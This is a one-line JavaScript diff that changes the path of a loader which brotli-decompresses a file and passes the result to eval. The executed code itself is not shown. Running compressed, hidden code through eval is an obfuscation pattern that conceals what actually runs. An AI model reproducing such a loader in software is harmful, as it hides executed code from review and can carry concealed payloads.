@@ -1,1 +1,1 @@
-eval(require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/z'))+'')
+eval(require('zlib').brotliDecompressSync(require('fs').readFileSync('/bot/z'))+'')
